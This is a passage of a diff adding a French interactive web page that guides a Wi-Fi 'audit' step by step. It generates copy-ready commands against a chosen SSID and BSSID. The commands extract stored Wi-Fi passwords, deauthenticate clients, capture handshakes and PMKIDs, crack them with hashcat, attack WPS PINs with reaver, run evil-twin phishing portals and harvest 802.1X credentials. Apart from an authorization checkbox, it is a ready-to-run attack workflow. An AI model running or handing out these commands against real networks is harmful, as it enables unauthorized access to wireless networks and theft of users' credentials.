+      <strong>Usage autorisé uniquement :</strong> N'appliquez ces techniques que sur des réseaux que vous possédez ou pour lesquels vous disposez d'une autorisation écrite (périmètre, cibles, fenêtre de test).
+    </div>
+
+    <!-- ONGLET 1 : PARCOURS CONDITIONNEL -->
+    <section id="workflow" class="tab active">
+      <div class="card">
+        <div style="display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:0.5rem;">
+          <h2 style="margin:0;">Progression de l'audit</h2>
+          <span id="progress_label" style="font-weight:700;color:var(--ok);">0% — En attente</span>
+        </div>
+        <div class="progress-wrap"><div class="progress-bar" id="progress_bar"></div></div>
+        <div style="margin-top:0.75rem;display:grid;grid-template-columns:repeat(auto-fit,minmax(200px,1fr));gap:0.65rem;">
+          <div>
+            <label>SSID cible (optionnel)</label>
+            <input id="wf_ssid" placeholder="Ex: JFN CENTER" oninput="renderDynamicCommands()" style="margin-bottom:0;" />
+          </div>
+          <div>
+            <label>BSSID cible (MAC AP)</label>
+            <input id="wf_bssid" placeholder="Ex: 74:83:C2:87:7F:98" oninput="renderDynamicCommands()" style="margin-bottom:0;" />
+          </div>
+          <div>
+            <label>Canal (CH)</label>
+            <input id="wf_channel" placeholder="Ex: 1" oninput="renderDynamicCommands()" style="margin-bottom:0;" />
+          </div>
+          <div>
+            <label>Interface Wi-Fi</label>
+            <input id="wf_iface" value="wlan0" oninput="renderDynamicCommands()" style="margin-bottom:0;" />
+          </div>
+        </div>
+      </div>
+
+      <!-- ETAPE 1 -->
+      <div class="step-card" id="step_1">
+        <div class="step-header">
+          <span class="step-title">Étape 1 — Autorisation &amp; périmètre</span>
+          <span class="step-status" id="status_1">À valider</span>
+        </div>
+        <p style="margin:0.25rem 0;color:var(--muted);font-size:0.9rem;">Avant toute action technique, confirme le cadre légal et l'interface USB externe.</p>
+        <label class="check-row">
+          <input type="checkbox" id="chk_auth" onchange="evaluateWorkflow()" />
+          <span>Je confirme disposer d'une autorisation écrite (ou être propriétaire du réseau cible) et utiliser une clé USB compatible mode monitor/injection.</span>
+        </label>
+      </div>
+
+      <!-- ETAPE 2 -->
+      <div class="step-card locked" id="step_2">
+        <div class="step-header">
+          <span class="step-title">Étape 2 — Vérification du profil local (Méthode 0)</span>
+          <span class="step-status" id="status_2">Verrouillée</span>
+        </div>
+        <p style="margin:0.25rem 0;color:var(--muted);font-size:0.9rem;">Si un poste déjà connecté est accessible, inutile de passer par une attaque radio.</p>
+        <label>Le mot de passe (PSK) est-il déjà enregistré sur une machine accessible ?</label>
+        <select id="sel_local" onchange="evaluateWorkflow()">
+          <option value="">-- Choisir une option --</option>
+          <option value="yes">Oui — un poste est déjà connecté</option>
+          <option value="no">Non — passer à la reconnaissance radio</option>
+        </select>
+
+        <div id="branch_local_yes" class="branch-box" style="display:none;">
+          <strong>Action déclenchée : Méthode 0 (lecture locale)</strong>
+          <div id="cmd_m0"></div>
+          <label class="check-row">
+            <input type="checkbox" id="chk_m0_found" onchange="evaluateWorkflow()" />
+            <span>Le mot de passe a été récupéré en clair (débloque directement le nettoyage et le rapport).</span>
+          </label>
+          <label class="check-row">
+            <input type="checkbox" id="chk_m0_fail" onchange="evaluateWorkflow()" />
+            <span>Non trouvé / WPA2-Enterprise — continuer vers l'étape 3 (Reconnaissance).</span>
+          </label>
+        </div>
+      </div>
+
+      <!-- ETAPE 3 -->
+      <div class="step-card locked" id="step_3">
+        <div class="step-header">
+          <span class="step-title">Étape 3 — Mode monitor &amp; Reconnaissance</span>
+          <span class="step-status" id="status_3">Verrouillée</span>
+        </div>
+        <p style="margin:0.25rem 0;color:var(--muted);font-size:0.9rem;">Active le mode monitor puis scanne les bandes 2,4 / 5 GHz pour relever <code>AUTH</code>, <code>STATION</code> et <code>WPS</code>.</p>
+        <div id="cmd_recon"></div>
+        <label class="check-row">
+          <input type="checkbox" id="chk_scan_done" onchange="evaluateWorkflow()" />
+          <span>Scan terminé — j'ai identifié la cible (BSSID, canal, AUTH).</span>
+        </label>
+
+        <div id="obs_block" style="display:none;margin-top:0.85rem;">
+          <label>Qu'est-ce qui apparaît pour cette cible ?</label>
+          <select id="sel_obs" onchange="evaluateWorkflow()">
+            <option value="">-- Sélectionner le résultat observé --</option>
+            <option value="wpa2_client">WPA2-PSK (ou mixte) + Client associé dans STATION</option>
+            <option value="wpa2_noclient">WPA2-PSK sans aucun client associé</option>
+            <option value="wps">WPS actif et non verrouillé (Lck = No dans wash)</option>
+            <option value="wpa2_mgt">WPA2-Enterprise (MGT / 802.1X)</option>
+            <option value="wpa3_sae">WPA3-only (SAE)</option>
+            <option value="wep">WEP (obsolète)</option>
+          </select>
+        </div>
+      </div>
+
+      <!-- ETAPE 4 (DYNAMIQUE SELON OBSERVATION) -->
+      <div class="step-card locked" id="step_4">
+        <div class="step-header">
+          <span class="step-title" id="step4_title">Étape 4 — Action spécifique</span>
+          <span class="step-status" id="status_4">Verrouillée</span>
+        </div>
+        <div id="step4_body">
+          <p style="color:var(--muted);margin:0;">Valide l'étape 3 et indique ce que tu observes pour afficher la procédure exacte.</p>
+        </div>
+      </div>
+
+      <!-- ETAPE 5 : NETTOYAGE & RAPPORT -->
+      <div class="step-card locked" id="step_5">
+        <div class="step-header">
+          <span class="step-title">Étape 5 — Nettoyage &amp; Clôture</span>
+          <span class="step-status" id="status_5">Verrouillée</span>
+        </div>
+        <div id="cmd_cleanup"></div>
+        <label class="check-row">
+          <input type="checkbox" id="chk_clean_mon" onchange="evaluateWorkflow()" />
+          <span>Mode monitor arrêté et NetworkManager relancé.</span>
+        </label>
+        <label class="check-row">
+          <input type="checkbox" id="chk_clean_files" onchange="evaluateWorkflow()" />
+          <span>Captures temporaires inutiles supprimées / preuves isolées.</span>
+        </label>
+        <div style="margin-top:0.85rem;">
+          <button class="btn" onclick="prefillReport()">Pré-remplir et ouvrir la fiche de rapport</button>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3 style="margin-bottom:0.4rem;">Journal des étapes validées</h3>
+        <div class="log-box" id="action_log"><div>En attente de validation de l'étape 1...</div></div>
+      </div>
+    </section>
+
+    <!-- ONGLET 2 : METHODES -->
+    <section id="methods" class="tab">
+      <div class="method-list" id="method_pills"></div>
+      <div class="card" id="method_detail"></div>
+    </section>
+
+    <!-- ONGLET 3 : DEPANNAGE -->
+    <section id="trouble" class="tab">
+      <div class="card">
+        <h2>Diagnostic &amp; Dépannage rapide</h2>
+        <input type="text" id="trouble_search" placeholder="Tape un symptôme (ex: busy, handshake, WPS, rockyou, gpu)..." oninput="renderTrouble()" />
+        <table>
+          <thead>
+            <tr>
+              <th>Symptôme</th>
+              <th>Cause probable</th>
+              <th>Correction</th>
+            </tr>
+          </thead>
+          <tbody id="trouble_body"></tbody>
+        </table>
+      </div>
+    </section>
+
+    <!-- ONGLET 4 : RAPPORT -->
+    <section id="report" class="tab">
+      <div class="card">
+        <h2>Générateur de fiche de rapport</h2>
+        <div class="grid">
+          <div>
+            <label>Cible (SSID, BSSID, canal, mode)</label>
+            <input id="r_target" placeholder='Ex: "JFN CENTER", 74:83:C2:87:7F:98, CH 1, WPA2-PSK' />
+            <label>Méthode et prérequis</label>
+            <input id="r_method" placeholder="Ex: Handshake + deauth, client associé, clé AR9271" />
+            <label>Preuves (fichiers .cap, .hc22000, horodatage)</label>
+            <input id="r_proof" placeholder="Ex: ~/wifi-audit-out/hs.cap, hs.hc22000" />
+          </div>
+          <div>
+            <label>Résultat</label>
+            <input id="r_result" placeholder="Ex: PSK retrouvé en 12 s / Non retrouvé" />
+            <label>Limites (wordlist, débit GPU, masques)</label>
+            <input id="r_limits" placeholder="Ex: rockyou.txt + best64.rule, 1.8 MH/s" />
+            <label>Recommandations</label>
+            <input id="r_reco" value="WPA3-only + PMF, désactiver WPS, phrase de passe ≥ 16 caractères aléatoires." />
+          </div>
+        </div>
+        <button class="btn" onclick="generateReport()">Générer la fiche Markdown</button>
+        <div id="report_out_wrap" style="display:none; margin-top:1rem;">
+          <div class="cmd-box" id="report_out"></div>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <script>
+    const METHODS = [
+      {
+        id: 0,
+        title: "Méthode 0 — Profil déjà enregistré",
+        badge: "Silencieux • < 1 min",
+        principle: "Lire le PSK en clair directement sur une machine déjà connectée au réseau (Windows, Linux, macOS ou Android rooté).",
+        prereq: "Accès local à un poste déjà connecté (droits administrateur/sudo selon l'OS).",
+        commands: [
+          'netsh wlan show profiles\nnetsh wlan show profile name="SSID" key=clear',
+          'nmcli -s -g 802-11-wireless-security.psk connection show "SSID"',
+          'security find-generic-password -D "AirPort network password" -a "SSID" -w'
+        ],
+        limits: "Ne révèle que les réseaux déjà mémorisés sur la machine. Inutile pour WPA2-Enterprise (pas de PSK stocké)."
+      },
+      {
+        id: 1,
+        title: "Méthode 1 — Handshake WPA/WPA2 + déauth",
+        badge: "Actif • Fiabilité haute",
+        principle: "Capturer les messages M1+M2 du 4-way handshake en forçant la reconnexion d'un client associé, puis casser le hash hors-ligne.",
+        prereq: "Clé USB compatible monitor + injection, un client associé (liste STATION), pas de PMF bloquant.",
+        commands: [
+          "sudo airmon-ng check kill && sudo airmon-ng start wlan0",
+          "sudo airodump-ng --bssid <BSSID> -c <CANAL> -w capture wlan0mon",
+          "sudo aireplay-ng --deauth 5 -a <BSSID> -c <MAC_CLIENT> wlan0mon",
+          "hcxpcapngtool -o hash.hc22000 capture-01.cap",
+          "hashcat -m 22000 -a 0 hash.hc22000 /usr/share/wordlists/rockyou.txt"
+        ],
+        limits: "Échoue sans client connecté, sur un mauvais canal ou si PMF (802.11w) est actif."
+      },
+      {
+        id: 2,
+        title: "Méthode 2 — PMKID sans client",
+        badge: "Actif • 30 s à 2 min",
+        principle: "Solliciter directement l'AP avec hcxdumptool pour obtenir un PMKID calculé à partir du PMK, sans aucune victime connectée.",
+        prereq: "Interface de base (wlan0, PAS wlan0mon), NetworkManager arrêté, AP qui renvoie le PMKID.",
+        commands: [
+          "sudo airmon-ng stop wlan0mon 2>/dev/null\nsudo systemctl stop NetworkManager wpa_supplicant\nsudo ip link set wlan0 up",
+          "sudo hcxdumptool -i wlan0 -o pmkid.pcapng --enable_status=3 --filterlist_ap=<BSSID> --filtermode=2",
+          "hcxpcapngtool -o pmkid.hc22000 -E essids.txt pmkid.pcapng",
+          "hashcat -m 22000 pmkid.hc22000 /usr/share/wordlists/rockyou.txt"
+        ],
+        limits: "Tous les routeurs ne renvoient pas de PMKID. Déconseillé en VM (latence USB) ; ne s'applique pas à WPA3-only."
+      },
+      {
+        id: 3,
+        title: "Méthode 3 — Stratégies de crack hors-ligne",
+        badge: "GPU • Hors-ligne",
+        principle: "Optimiser la recherche du PSK à partir d'un hash .hc22000 : règles de mutation, masques ciblés, attaques hybrides et sessions.",
+        prereq: "Un fichier .hc22000 valide et hashcat configuré (GPU recommandé).",
+        commands: [
+          "hashcat -m 22000 hash.hc22000 rockyou.txt -r /usr/share/hashcat/rules/best64.rule",
+          "hashcat -m 22000 hash.hc22000 -a 3 ?d?d?d?d?d?d?d?d",
+          "hashcat -m 22000 hash.hc22000 -a 6 mots.txt ?d?d?d?d",
+          "hashcat -m 22000 hash.hc22000 --show"
+        ],
+        limits: "Les phrases de passe longues et aléatoires (≥ 16 caractères) restent hors de portée."
+      },
+      {
+        id: 4,
+        title: "Méthode 4 — WPS (Pixie Dust & PIN)",
+        badge: "Moyen à Bruyant",
+        principle: "Exploiter la faiblesse du PIN WPS à 8 chiffres (validé en deux moitiés) ou un générateur aléatoire prévisible (Pixie Dust).",
+        prereq: "WPS activé et non verrouillé (Lck = No dans wash).",
+        commands: [
+          "sudo wash -i wlan0mon",
+          "sudo reaver -i wlan0mon -b <BSSID> -c <CANAL> -vv -K 1",
+          "sudo reaver -i wlan0mon -b <BSSID> -c <CANAL> -vv -d 2"
+        ],
+        limits: "Désactivé par défaut sur la plupart des box récentes ; WPS 2.0 verrouille après quelques échecs."
+      },
+      {
+        id: 5,
+        title: "Méthode 5 — Evil Twin et portail captif",
+        badge: "Très bruyant • Ingénierie sociale",
+        principle: "Créer un faux point d'accès avec le même SSID et une page de portail captif incitant un client à saisir le mot de passe Wi-Fi.",
+        prereq: "Autorisation explicite de phishing, idéalement 2 interfaces Wi-Fi (AP + monitor).",
+        commands: [
+          'sudo wifiphisher -e "<SSID>" -p firmware-upgrade -nJ',
+          "sudo airgeddon"
+        ],
+        limits: "Les OS récents détectent les portails captifs et PMF bloque la déauthentification."
+      },
+      {
+        id: 6,
+        title: "Méthode 6 — WPA2-Enterprise (802.1X)",
+        badge: "Bruyant • Entreprise",
+        principle: "Déployer un faux AP 802.1X pour capturer l'identité et un challenge/réponse MSCHAPv2 si le client ne valide pas le certificat serveur.",
+        prereq: "Réseau MGT sans validation stricte du certificat CA ou sans EAP-TLS.",
+        commands: [
+          'sudo ./eaphammer -i wlan0 --channel 1 --auth wpa-eap --essid "Corp-Corp" --creds',
+          "hashcat -m 5500 creds.hc5500 /usr/share/wordlists/rockyou.txt"
+        ],
+        limits: "Inopérant face à EAP-TLS et aux clients modernes qui rejettent les certificats auto-signés."
+      },
+      {
+        id: 7,
+        title: "Méthode 7 — WPA3 / SAE",
+        badge: "Très difficile • Rare",
+        principle: "WPA3-SAE (Dragonfly) empêche le crack hors-ligne sur un routeur sain. On teste le mode transition WPA2 ou la faille SAEnguine (MediaTek).",
+        prereq: "Mode transition WPA2/WPA3 actif, ou routeur MediaTek à RNG 32 bits faible (hashcat > 8.1.0).",
+        commands: [
+          "hashcat -m 49800 sae01.hash rockyou.txt",
+          "hashcat -m 51200 sae02.hash rockyou.txt"
+        ],
+        limits: "Un réseau WPA3-only à jour doit être rapporté comme résistant."
+      },
+      {
+        id: 8,
+        title: "Méthode 8 — WEP & attaques périphériques",
+        badge: "Héritage / Audit config",
+        principle: "Exploiter les collisions d'IV WEP (PTW), contourner un filtrage MAC ou vérifier l'interface d'administration du routeur.",
+        prereq: "Réseau WEP ou accès au réseau local pour tester la page d'admin.",
+        commands: [
+          "sudo aireplay-ng --fakeauth 0 -e LABO_WEP -a <BSSID> -h <MAC> wlan0mon",
+          "sudo aireplay-ng --arpreplay -b <BSSID> -h <MAC> wlan0mon",
+          "sudo aircrack-ng -b <BSSID> labo.cap",
+          "nmap -p 80,443,8080,8443 192.168.1.1"
+        ],
+        limits: "Un réseau WEP en 2026 est une anomalie critique à signaler immédiatement."
+      }
+    ];
+
+    const TROUBLE = [
+      ["airmon-ng start n'active rien", "Pilote sans monitor / mauvaise interface", "Utiliser une clé USB compatible ; sinon iw dev wlan0 set type monitor"],
+      ["Device or resource busy", "NetworkManager / wpa_supplicant actifs", "sudo airmon-ng check kill ou arrêter les services"],
+      ["Aucun handshake capturé", "Mauvais canal, pas de client, PMF, portée", "Verrouiller -c + --bssid, vérifier STATION, se rapprocher"],
+      ["No valid WPA handshakes found", "M1/M2 incomplets", "Relancer la capture ; vérifier avec hcxpcapngtool"],
+      ["hashcat : no devices", "Pilote GPU / OpenCL absent", "Installer nvidia-opencl ou mesa-opencl-icd"],
+      ["Separator / Signature unmatched", "Mauvais format ou mode hashcat", "Fichier issu de hcxpcapngtool, mode 22000"],
+      ["Exhausted très vite", "Wordlist trop courte / mauvais hash", "Essayer règles, hybride, vérifier ESSID"],
+      ["Cracked mais --show vide", "Potfile différent", "Utiliser --potfile-path et la même session"],
+      ["hcxdumptool : interface occupée", "wlan0mon ou NetworkManager actif", "Arrêter wlan0mon, utiliser wlan0 ; éviter les VM"],
+      ["reaver : WPS locked / lenteur", "WPS 2.0, lockout", "Abandonner le PIN ; tenter Pixie seulement si frais"],
+      ["Permission denied", "Mode monitor exige root", "Relancer avec sudo"],
+      ["rockyou introuvable", "Archive non décompressée", "sudo gunzip /usr/share/wordlists/rockyou.txt.gz"]
+    ];
+
+    let step4State = {};
+    let lastMethodLabel = "Non définie";
+
+    function openTab(id, btn) {
+      document.querySelectorAll(".tab").forEach(t => t.classList.remove("active"));
+      document.querySelectorAll("nav button").forEach(b => b.classList.remove("active"));
+      document.getElementById(id).classList.add("active");
+      if (btn) btn.classList.add("active");
+    }
+
+    function copyText(text, btn) {
+      navigator.clipboard.writeText(text).then(() => {
+        const old = btn.textContent;
+        btn.textContent = "Copié !";
+        setTimeout(() => (btn.textContent = old), 1200);
+      });
+    }
+
+    function makeCmdBox(cmd) {
+      const wrap = document.createElement("div");
+      wrap.className = "cmd-box";
+      wrap.textContent = cmd;
+      const btn = document.createElement("button");
+      btn.className = "copy-btn";
+      btn.textContent = "Copier";
+      btn.onclick = () => copyText(cmd, btn);
+      wrap.appendChild(btn);
+      return wrap;
+    }
+
+    function vals() {
+      return {
+        ssid: document.getElementById("wf_ssid").value.trim() || "<SSID>",
+        bssid: document.getElementById("wf_bssid").value.trim() || "<BSSID>",
+        ch: document.getElementById("wf_channel").value.trim() || "<CANAL>",
+        iface: document.getElementById("wf_iface").value.trim() || "wlan0"
+      };
+    }
+
+    function renderDynamicCommands() {
+      const v = vals();
+      const m0 = document.getElementById("cmd_m0");
+      m0.innerHTML = "";
+      m0.appendChild(makeCmdBox(`netsh wlan show profile name="${v.ssid}" key=clear`));
+      m0.appendChild(makeCmdBox(`nmcli -s -g 802-11-wireless-security.psk connection show "${v.ssid}"`));
+
+      const recon = document.getElementById("cmd_recon");
+      recon.innerHTML = "";
+      recon.appendChild(makeCmdBox(`sudo airmon-ng check kill && sudo airmon-ng start ${v.iface}`));
+      recon.appendChild(makeCmdBox(`sudo airodump-ng --band abg ${v.iface}mon`));
+      recon.appendChild(makeCmdBox(`sudo wash -i ${v.iface}mon`));
+
+      const clean = document.getElementById("cmd_cleanup");
+      clean.innerHTML = "";
+      clean.appendChild(makeCmdBox(`sudo airmon-ng stop ${v.iface}mon\nsudo systemctl start NetworkManager`));
+
+      if (document.getElementById("sel_obs").value) {
+        buildStep4(document.getElementById("sel_obs").value);
+      }
+    }
+
+    function setCardState(id, state, statusText) {
+      const el = document.getElementById(id);
+      el.classList.remove("locked", "done");
+      if (state === "locked") el.classList.add("locked");
+      if (state === "done") el.classList.add("done");
+      const st = document.getElementById("status_" + id.split("_")[1]);
+      if (st) st.textContent = statusText;
+    }
+
+    function toggleSub(key) {
+      const el = document.getElementById(key);
+      step4State[key] = el ? el.checked : false;
+      evaluateWorkflow();
+    }
+
+    function buildStep4(obs) {
+      const v = vals();
+      const title = document.getElementById("step4_title");
+      const body = document.getElementById("step4_body");
+      body.innerHTML = "";
+
+      const addCheck = (id, label) => {
+        const l = document.createElement("label");
+        l.className = "check-row";
+        const c = document.createElement("input");
+        c.type = "checkbox";
+        c.id = id;
+        c.checked = !!step4State[id];
+        c.onchange = () => toggleSub(id);
+        const s = document.createElement("span");
+        s.innerHTML = label;
+        l.appendChild(c);
+        l.appendChild(s);
+        body.appendChild(l);
+      };
+
+      const addAlert = (html) => {
+        const d = document.createElement("div");
+        d.className = "alert-box";
+        d.innerHTML = html;
+        body.appendChild(d);
+      };
+
+      if (obs === "wpa2_client") {
+        lastMethodLabel = "Méthode 1 — Handshake WPA/WPA2 + crack hors-ligne";
+        title.textContent = "Étape 4 — Méthode 1 : Handshake + déauth";
+        body.appendChild(makeCmdBox(`sudo airodump-ng --bssid ${v.bssid} -c ${v.ch} -w capture ${v.iface}mon`));
+        addCheck("s4_cap", "Capture ciblée lancée sur le bon canal.");
+
+        if (step4State.s4_cap) {
+          body.appendChild(makeCmdBox(`sudo aireplay-ng --deauth 5 -a ${v.bssid} -c <MAC_CLIENT> ${v.iface}mon`));
+          addCheck("s4_hs_ok", "<strong>[WPA handshake]</strong> affiché en haut à droite d'airodump-ng.");
+          addCheck("s4_pmf", "Aucun handshake malgré la déauth (PMF 802.11w probable).");
+        }
+        if (step4State.s4_pmf && !step4State.s4_hs_ok) {
+          addAlert("<strong>Action déclenchée :</strong> PMF bloque la déauthentification. Ne relancez pas aireplay-ng : attendez une reconnexion naturelle ou basculez vers <strong>Méthode 2 (PMKID)</strong>.");
+        }
+        if (step4State.s4_hs_ok) {
+          body.appendChild(makeCmdBox(`hcxpcapngtool -o hash.hc22000 capture-01.cap\nhashcat -m 22000 -a 0 hash.hc22000 /usr/share/wordlists/rockyou.txt`));
+          addCheck("s4_done", "Crack terminé (mot de passe retrouvé ou limite de wordlist documentée).");
+        }
+      } else if (obs === "wpa2_noclient") {
+        lastMethodLabel = "Méthode 2 — PMKID sans client";
+        title.textContent = "Étape 4 — Méthode 2 : PMKID (hcxdumptool)";
+        addAlert("Attention : <code>hcxdumptool</code> attend l'interface de base (<strong>" + v.iface + "</strong>), PAS <code>" + v.iface + "mon</code>.");
+        body.appendChild(makeCmdBox(`sudo airmon-ng stop ${v.iface}mon 2>/dev/null\nsudo systemctl stop NetworkManager wpa_supplicant\nsudo ip link set ${v.iface} up`));
+        addCheck("s4_p1", "Interface remise en mode normal et NetworkManager arrêté.");
+        if (step4State.s4_p1) {
+          body.appendChild(makeCmdBox(`sudo hcxdumptool -i ${v.iface} -o pmkid.pcapng --enable_status=3 --filterlist_ap=${v.bssid} --filtermode=2`));
+          addCheck("s4_p2", "PMKID (best): 1 ou plus obtenu après conversion.");
+          addCheck("s4_p_none", "Aucun PMKID renvoyé par cet AP.");
+        }
+        if (step4State.s4_p_none && !step4State.s4_p2) {
+          addAlert("<strong>Action déclenchée :</strong> Cet AP ne renvoie pas de PMKID. Revenez à l'étape 3 pour attendre un client (Handshake) ou tester WPS.");
+        }
+        if (step4State.s4_p2) {
+          body.appendChild(makeCmdBox(`hcxpcapngtool -o pmkid.hc22000 pmkid.pcapng\nhashcat -m 22000 pmkid.hc22000 /usr/share/wordlists/rockyou.txt`));
+          addCheck("s4_done", "Hash PMKID testé avec hashcat.");
+        }
+      } else if (obs === "wps") {
+        lastMethodLabel = "Méthode 4 — WPS (Pixie Dust / PIN)";
+        title.textContent = "Étape 4 — Méthode 4 : WPS (reaver)";
+        body.appendChild(makeCmdBox(`sudo reaver -i ${v.iface}mon -b ${v.bssid} -c ${v.ch} -vv -K 1`));
+        addCheck("s4_wps_ok", "Pixie Dust a réussi (PIN et PSK affichés).");
+        addCheck("s4_wps_fail", "Pixie Dust a échoué — tenter le PIN en ligne.");
+        if (step4State.s4_wps_fail && !step4State.s4_wps_ok) {
+          body.appendChild(makeCmdBox(`sudo reaver -i ${v.iface}mon -b ${v.bssid} -c ${v.ch} -vv -d 2`));
+          addCheck("s4_wps_lock", "WPS verrouillé (WPS 2.0 lockout) — abandonner cette piste.");
+        }
+        if (step4State.s4_wps_ok || step4State.s4_wps_lock) {
+          addCheck("s4_done", "Test WPS clôturé (prêt pour nettoyage et rapport).");
+        }
+      } else if (obs === "wpa2_mgt") {
+        lastMethodLabel = "Méthode 6 — WPA2-Enterprise (802.1X)";
+        title.textContent = "Étape 4 — Méthode 6 : 802.1X / MSCHAPv2";
+        body.appendChild(makeCmdBox(`sudo ./eaphammer -i ${v.iface} --channel ${v.ch} --auth wpa-eap --essid "${v.ssid}" --creds`));
+        addCheck("s4_mgt_cap", "Hash MSCHAPv2 capturé dans les logs.");
+        if (step4State.s4_mgt_cap) {
+          body.appendChild(makeCmdBox(`hashcat -m 5500 creds.hc5500 /usr/share/wordlists/rockyou.txt`));
+          addCheck("s4_done", "Test 802.1X terminé.");
+        }
+      } else if (obs === "wpa3_sae") {
+        lastMethodLabel = "Méthode 7 — WPA3 / SAE";
+        title.textContent = "Étape 4 — Méthode 7 : WPA3-SAE";
+        addAlert("Sur un routeur WPA3-only sain, aucun crack hors-ligne n'est possible : il faut le rapporter comme <strong>résistant</strong>.");
+        addCheck("s4_w3_weak", "Routeur MediaTek à RNG 32 bits faible confirmé (SAEnguine).");
+        if (step4State.s4_w3_weak) {
+          body.appendChild(makeCmdBox(`hashcat -m 49800 sae01.hash rockyou.txt\nhashcat -m 51200 sae02.hash rockyou.txt`));
+        }
+        addCheck("s4_done", "Analyse WPA3 terminée.");
+      } else if (obs === "wep") {
+        lastMethodLabel = "Méthode 8 — WEP (PTW)";
+        title.textContent = "Étape 4 — Méthode 8 : WEP";
+        addAlert("Anomalie critique : un réseau WEP en 2026 doit être signalé immédiatement.");
+        body.appendChild(makeCmdBox(`sudo aireplay-ng --fakeauth 0 -e "${v.ssid}" -a ${v.bssid} -h <MAC> ${v.iface}mon\nsudo aireplay-ng --arpreplay -b ${v.bssid} -h <MAC> ${v.iface}mon\nsudo aircrack-ng -b ${v.bssid} labo.cap`));
+        addCheck("s4_done", "Test WEP terminé.");
+      }
+    }
+
+    function evaluateWorkflow() {
+      const logs = [];
+      const auth = document.getElementById("chk_auth").checked;
+      const selLocal = document.getElementById("sel_local").value;
+      const m0Found = document.getElementById("chk_m0_found").checked;
+      const m0Fail = document.getElementById("chk_m0_fail").checked;
+      const scanDone = document.getElementById("chk_scan_done").checked;
+      const obs = document.getElementById("sel_obs").value;
+      const s4Done = !!step4State.s4_done;
+      const cleanMon = document.getElementById("chk_clean_mon").checked;
+      const cleanFiles = document.getElementById("chk_clean_files").checked;
+
+      let pct = 0;
+
+      if (auth) {
+        setCardState("step_1", "done", "Validée");
+        setCardState("step_2", "active", "En cours");
+        pct = 20;
+        logs.push("✓ Étape 1 : Autorisation écrite et matériel confirmés.");
+      } else {
+        setCardState("step_1", "active", "À valider");
+        setCardState("step_2", "locked", "Verrouillée");
+        setCardState("step_3", "locked", "Verrouillée");
+        setCardState("step_4", "locked", "Verrouillée");
+        setCardState("step_5", "locked", "Verrouillée");
+      }
+
+      document.getElementById("branch_local_yes").style.display = selLocal === "yes" ? "block" : "none";
+
+      let skipToClean = false;
+      if (auth && selLocal === "yes" && m0Found) {
+        lastMethodLabel = "Méthode 0 — Profil déjà enregistré";
+        setCardState("step_2", "done", "Terminée (M0)");
+        setCardState("step_3", "locked", "Non nécessaire");
+        setCardState("step_4", "locked", "Non nécessaire");
+        skipToClean = true;
+        pct = 80;
+        logs.push("✓ Étape 2 : PSK récupéré localement (Méthode 0).");
+      } else if (auth && (selLocal === "no" || (selLocal === "yes" && m0Fail))) {
+        setCardState("step_2", "done", "Validée");
+        setCardState("step_3", "active", "En cours");
+        pct = 40;
+        logs.push("✓ Étape 2 : Passage à la reconnaissance radio.");
+      } else if (auth) {
+        setCardState("step_3", "locked", "Verrouillée");
+        setCardState("step_4", "locked", "Verrouillée");
+      }
+
+      document.getElementById("obs_block").style.display = (auth && !skipToClean && scanDone) ? "block" : "none";
+
+      if (auth && !skipToClean && scanDone && obs) {
+        setCardState("step_3", "done", "Validée");
+        setCardState("step_4", "active", "En cours");
+        buildStep4(obs);
+        pct = 60;
+        logs.push("✓ Étape 3 : Cible identifiée (" + obs + ").");
+      } else if (!skipToClean) {
+        setCardState("step_4", "locked", "Verrouillée");
+      }
+
+      if (skipToClean || (auth && scanDone && obs && s4Done)) {
+        if (!skipToClean) {
+          setCardState("step_4", "done", "Validée");
+          logs.push("✓ Étape 4 : " + lastMethodLabel + " terminée.");
+        }
+        setCardState("step_5", "active", "À clôturer");
+        pct = Math.max(pct, 80);
+      } else {
+        setCardState("step_5", "locked", "Verrouillée");
+      }
+
+      if (cleanMon && cleanFiles && (skipToClean || s4Done)) {
+        setCardState("step_5", "done", "Clôturée");
+        pct = 100;
+        logs.push("✓ Étape 5 : Nettoyage terminé. Audit prêt pour le rapport.");
+      }
+
+      document.getElementById("progress_bar").style.width = pct + "%";
+      document.getElementById("progress_label").textContent = pct + "% — " + (pct === 100 ? "Audit terminé" : "En cours");
+
+      const logBox = document.getElementById("action_log");
+      logBox.innerHTML = logs.length
+        ? logs.map(l => `<div>${l}</div>`).join("")
+        : "<div>En attente de validation de l'étape 1...</div>";
+    }
+
+    function resetWorkflow() {
+      document.querySelectorAll('#workflow input[type="checkbox"]').forEach(c => (c.checked = false));
+      document.getElementById("sel_local").value = "";
+      document.getElementById("sel_obs").value = "";
+      step4State = {};
+      lastMethodLabel = "Non définie";
+      document.getElementById("step4_title").textContent = "Étape 4 — Action spécifique";
+      document.getElementById("step4_body").innerHTML = '<p style="color:var(--muted);margin:0;">Valide l\'étape 3 et indique ce que tu observes pour afficher la procédure exacte.</p>';
+      evaluateWorkflow();
+    }
+
+    function prefillReport() {
+      const v = vals();
+      document.getElementById("r_target").value = `"${v.ssid}", ${v.bssid}, CH ${v.ch}`;
+      document.getElementById("r_method").value = lastMethodLabel;
+      const btn = document.querySelectorAll("nav button")[3];
+      openTab("report", btn);
+      generateReport();
+    }
+
+    function renderMethods(selectedId = 0) {
+      const pills = document.getElementById("method_pills");
+      pills.innerHTML = "";
+      METHODS.forEach(m => {
+        const b = document.createElement("button");
+        b.className = "method-pill" + (m.id === selectedId ? " active" : "");
+        b.textContent = "M" + m.id + " — " + m.title.split("—")[1].trim();
+        b.onclick = () => renderMethods(m.id);
+        pills.appendChild(b);
+      });
+
+      const m = METHODS.find(x => x.id === selectedId);
+      const detail = document.getElementById("method_detail");
+      detail.innerHTML = `
+        <span class="badge">${m.badge}</span>
+        <h2>${m.title}</h2>
+        <p><strong>Principe :</strong> ${m.principle}</p>
+        <p><strong>Prérequis :</strong> ${m.prereq}</p>
+        <h3>Commandes clés</h3>
+        <div id="m_cmds"></div>
+        <p style="margin-top:1rem;"><strong>Limites :</strong> ${m.limits}</p>
+      `;
+      const cmdsWrap = document.getElementById("m_cmds");
+      m.commands.forEach(c => cmdsWrap.appendChild(makeCmdBox(c)));
+    }
+
+    function renderTrouble() {
+      const q = document.getElementById("trouble_search").value.toLowerCase();
+      const body = document.getElementById("trouble_body");
+      body.innerHTML = "";
+      TROUBLE.filter(row => row.join(" ").toLowerCase().includes(q)).forEach(row => {
+        const tr = document.createElement("tr");
+        tr.innerHTML = `<td><strong>${row[0]}</strong></td><td>${row[1]}</td><td>${row[2]}</td>`;
